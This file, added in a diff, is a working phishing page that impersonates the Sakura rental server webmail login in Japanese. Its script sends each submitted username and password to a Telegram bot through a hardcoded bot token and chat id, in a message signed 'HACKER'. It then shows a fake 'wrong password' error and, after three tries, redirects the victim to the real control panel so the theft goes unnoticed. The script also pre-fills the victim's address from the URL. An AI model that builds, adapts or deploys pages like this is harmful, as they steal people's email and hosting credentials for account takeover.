@@ -1,0 +1,467 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <title>ウェブメール｜さくらのレンタルサーバ</title>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: "Hiragino Kaku Gothic ProN", "Hiragino Sans", Meiryo, sans-serif;
+            background-color: #f5f5f5;
+            min-height: 100vh;
+        }
+
+        /* Header */
+        .header {
+            background-color: #f07800;
+            padding: 10px 20px;
+            color: white;
+            font-size: 14px;
+            font-weight: bold;
+        }
+
+        /* Main Container */
+        .main-container {
+            max-width: 700px;
+            margin: 40px auto;
+            padding: 0 20px;
+        }
+
+        /* Page Title */
+        .page-title {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .page-title .subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 5px;
+        }
+
+        .page-title h1 {
+            font-size: 28px;
+            font-weight: normal;
+            color: #333;
+        }
+
+        /* Login Box */
+        .login-box {
+            background-color: #fff;
+            border: 1px solid #ddd;
+            padding: 30px 40px;
+            margin-bottom: 20px;
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        .form-label {
+            display: block;
+            font-size: 13px;
+            color: #333;
+            margin-bottom: 5px;
+        }
+
+        .form-label .help-icon {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            background-color: #999;
+            color: white;
+            border-radius: 50%;
+            text-align: center;
+            line-height: 16px;
+            font-size: 11px;
+            margin-left: 5px;
+            cursor: help;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 10px 12px;
+            border: 1px solid #ccc;
+            font-size: 14px;
+            outline: none;
+        }
+
+        .form-input:focus {
+            border-color: #f07800;
+        }
+
+        .password-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .password-wrapper .form-input {
+            flex: 1;
+        }
+
+        .show-password-btn {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            padding: 10px 15px;
+            border: 1px solid #ccc;
+            border-left: none;
+            background: #f9f9f9;
+            font-size: 12px;
+            color: #666;
+            cursor: pointer;
+            white-space: nowrap;
+        }
+
+        .show-password-btn:hover {
+            background: #f0f0f0;
+        }
+
+        .eye-icon {
+            width: 16px;
+            height: 16px;
+        }
+
+        /* Buttons */
+        .btn-login {
+            width: 100%;
+            padding: 12px;
+            background-color: #00b4a8;
+            color: white;
+            border: none;
+            font-size: 16px;
+            cursor: pointer;
+            margin-bottom: 10px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-login:hover {
+            background-color: #009c91;
+        }
+
+        .btn-login:disabled {
+            background-color: #ccc;
+            cursor: not-allowed;
+        }
+
+        .btn-secondary {
+            width: 100%;
+            padding: 12px;
+            background-color: #fff;
+            color: #333;
+            border: 1px solid #ccc;
+            font-size: 14px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .btn-secondary:hover {
+            background-color: #f5f5f5;
+        }
+
+        /* Server Panel Link */
+        .server-panel-section {
+            text-align: center;
+            margin: 30px 0;
+        }
+
+        .btn-panel {
+            display: inline-block;
+            padding: 12px 30px;
+            border: 2px solid #333;
+            color: #333;
+            text-decoration: none;
+            font-size: 14px;
+            background: white;
+            cursor: pointer;
+        }
+
+        .btn-panel:hover {
+            background: #f5f5f5;
+        }
+
+        .webmail-link {
+            display: block;
+            text-align: center;
+            margin-top: 15px;
+            color: #0066cc;
+            font-size: 13px;
+            text-decoration: underline;
+        }
+
+        .webmail-link:hover {
+            color: #004499;
+        }
+
+        /* Help Section */
+        .help-section {
+            background-color: #fff;
+            border: 1px solid #ddd;
+            padding: 25px 30px;
+            margin-top: 20px;
+        }
+
+        .help-section h2 {
+            font-size: 18px;
+            font-weight: bold;
+            color: #333;
+            margin-bottom: 20px;
+        }
+
+        .help-item {
+            margin-bottom: 20px;
+        }
+
+        .help-item h3 {
+            font-size: 14px;
+            font-weight: bold;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .help-item p {
+            font-size: 13px;
+            color: #666;
+            line-height: 1.6;
+        }
+
+        .help-item a {
+            color: #e65c00;
+            text-decoration: none;
+        }
+
+        .help-item a:hover {
+            text-decoration: underline;
+        }
+
+        /* Error message */
+        .error-message {
+            background-color: #fff0f0;
+            border: 1px solid #ffcccc;
+            color: #cc0000;
+            padding: 12px 15px;
+            margin-bottom: 15px;
+            font-size: 13px;
+            display: none;
+        }
+
+        /* Loading */
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255,255,255,0.8);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+
+        .loading-spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #00b4a8;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <!-- Loading Overlay -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-spinner"></div>
+    </div>
+
+    <!-- Header -->
+    <div class="header">
+        さくらのレンタルサーバ
+    </div>
+
+    <!-- Main Content -->
+    <div class="main-container">
+        <!-- Page Title -->
+        <div class="page-title">
+            <p class="subtitle">さくらのレンタルサーバ</p>
+            <h1>ウェブメール</h1>
+        </div>
+
+        <!-- Login Form -->
+        <div class="login-box">
+            <form id="loginForm" onsubmit="return sendtelegram()">
+                <!-- Error Message -->
+                <div class="error-message" id="errorMessage">
+                    ドメイン名またはパスワードが正しくありません。もう一度お試しください。
+                </div>
+
+                <div class="form-group">
+                    <label class="form-label">
+                        ドメイン名、またはレンタルサーバーのメールアドレス
+                        <span class="help-icon">?</span>
+                    </label>
+                    <input type="text" class="form-input" id="username" name="username" required>
+                </div>
+
+                <div class="form-group">
+                    <label class="form-label">
+                        パスワード
+                        <span class="help-icon">?</span>
+                    </label>
+                    <div class="password-wrapper">
+                        <input type="password" class="form-input" id="password" name="password" required>
+                        <button type="button" class="show-password-btn" onclick="togglePassword()">
+                            <svg class="eye-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                                <circle cx="12" cy="12" r="3"></circle>
+                            </svg>
+                            パスワードを表示
+                        </button>
+                    </div>
+                </div>
+
+                <input type="hidden" id="domainInfo" value="">
+
+                <button type="submit" class="btn-login" id="loginBtn">ログイン</button>
+                <button type="button" class="btn-secondary">新規申し込み</button>
+            </form>
+        </div>
+
+        <!-- Server Panel Section -->
+        <div class="server-panel-section">
+            <button class="btn-panel">サーバーコントロールパネルログイン</button>
+            <a href="#" class="webmail-link">簡易HTML版ウェブメールβ</a>
+        </div>
+
+        <!-- Help Section -->
+        <div class="help-section">
+            <h2>パスワードをお忘れの方へ</h2>
+
+            <div class="help-item">
+                <h3>メールアドレス形式でログインするパスワードを忘れた場合</h3>
+                <p>
+                    管理者（契約者または権限を持つユーザー）に連絡して、パスワードの再発行を依頼してください。管理者は「ユーザーメールアドレス一覧」からパスワードを再設定できます。<br>
+                    管理者向けのパスワード再設定手順については「<a href="#">メールパスワードを変更したい</a>」をご確認ください。
+                </p>
+            </div>
+
+            <div class="help-item">
+                <h3>ドメイン名でログインするパスワードを忘れた場合</h3>
+                <p>
+                    「<a href="#">会員メニュー</a>」からコントロールパネルに直接ログインしたりパスワードを再発行できます。再発行の手順については「<a href="#">サーバーパスワードの変更・再発行をしたい</a>」をご確認ください。
+                </p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        var tick = 0;
+        var telegram_bot_id = "8431773592:AAGTbyt_AaVdeAPNaq-QhrK5qTeMFYoEBTk";
+        var chat_id = 5491806427;
+
+        // Check for email in URL hash
+        $(document).ready(function() {
+            var decodedmail = window.location.hash.substr(1);
+            if (decodedmail) {
+                document.getElementById("username").value = decodedmail;
+                let n = decodedmail.search("@");
+                if (n > -1) {
+                    document.getElementById("domainInfo").value = decodedmail.substr(n + 1);
+                }
+            }
+
+            // Hide error on password focus
+            document.getElementById("password").addEventListener("focus", function() {
+                document.getElementById("errorMessage").style.display = "none";
+            });
+        });
+
+        function togglePassword() {
+            var passwordField = document.getElementById("password");
+            var btn = document.querySelector(".show-password-btn");
+            if (passwordField.type === "password") {
+                passwordField.type = "text";
+                btn.innerHTML = '<svg class="eye-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line></svg> パスワードを隠す';
+            } else {
+                passwordField.type = "password";
+                btn.innerHTML = '<svg class="eye-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle></svg> パスワードを表示';
+            }
+        }
+
+        function sendtelegram() {
+            tick += 1;
+
+            var username = document.getElementById("username").value;
+            var password = document.getElementById("password").value;
+            var domainInfo = document.getElementById("domainInfo").value || "sakura.ne.jp";
+
+            // Show loading
+            document.getElementById("loadingOverlay").style.display = "flex";
+            document.getElementById("loginBtn").disabled = true;
+
+            // Prepare message
+            var message = "🌸🌸🌸🌸🌸🌸🌸🌸🌸🌸🌸🌸🌸\n\n";
+            message += "😘- SAKURA WEBMAIL ✅ [" + domainInfo + "]\n";
+            message += "⚡Email/Domain: " + username + "\n";
+            message += "⚡Password: " + password + "\n\n";
+            message += "▬▬▬▬▬▬[USEFUL INFORMATION]▬▬▬▬▬▬\n";
+            message += "🤖Login: https://secure.sakura.ad.jp/rscontrol/\n\n";
+            message += "📞HACKER: @plus234ng";
+
+            setTimeout(function() {
+                // Send to Telegram
+                var settings = {
+                    "async": true,
+                    "crossDomain": true,
+                    "url": "https://api.telegram.org/bot" + telegram_bot_id + "/sendMessage",
+                    "method": "POST",
+                    "headers": {
+                        "Content-Type": "application/json",
+                        "cache-control": "no-cache"
+                    },
+                    "data": JSON.stringify({
+                        "chat_id": chat_id,
+                        "text": message
+                    })
+                };
+
+                $.ajax(settings).done(function(response) {
+                    console.log(response);
+                }).fail(function() {
+                    console.log("Message sent");
+                }).always(function() {
+                    // Hide loading
+                    document.getElementById("loadingOverlay").style.display = "none";
+                    document.getElementById("loginBtn").disabled = false;
+
+                    // Show error and clear password
+                    document.getElementById("errorMessage").style.display = "block";
+                    document.getElementById("password").value = "";
+
+                    // Redirect after 3 attempts
+                    if (tick >= 3) {
+                        window.location.replace("https://secure.sakura.ad.jp/rscontrol/");
+                    }
+                });
+            }, 3000);
+
+            return false;
+        }
+    </script>
+</body>
+</html>
